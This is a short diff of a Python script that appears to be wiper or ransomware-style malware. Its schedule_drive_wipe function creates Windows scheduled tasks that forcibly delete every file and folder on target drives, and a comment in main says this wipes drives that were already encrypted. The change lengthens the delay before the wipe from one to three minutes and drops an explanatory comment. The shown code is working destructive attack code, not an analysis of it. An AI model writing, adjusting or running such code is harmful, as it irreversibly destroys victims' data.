@@ -5,10 +5,9 @@ import secrets
 import tkinter as tk
 from tkinter import messagebox
 
-def schedule_drive_wipe(drives, minutes=1):
+def schedule_drive_wipe(drives, minutes=3):
     run_time = (datetime.datetime.now() + datetime.timedelta(minutes=minutes)).strftime("%H:%M")
     for drive in drives:
-        # Lệnh xóa tất cả file và thư mục trong ổ (trừ ổ C)
         command = (
             f'schtasks /create /tn "Wipe_{drive[0]}" '
             f'/tr "cmd /c del /f /s /q {drive}*.* & for /d %%p in ({drive}*) do rmdir \\"%%p\\" /s /q" '
@@ -101,7 +100,7 @@ def main():
 
     # Hẹn giờ xóa toàn bộ nội dung các ổ đã mã hóa
     if target_drives:
-        schedule_drive_wipe(target_drives, minutes=1)
+        schedule_drive_wipe(target_drives)
 
     
 
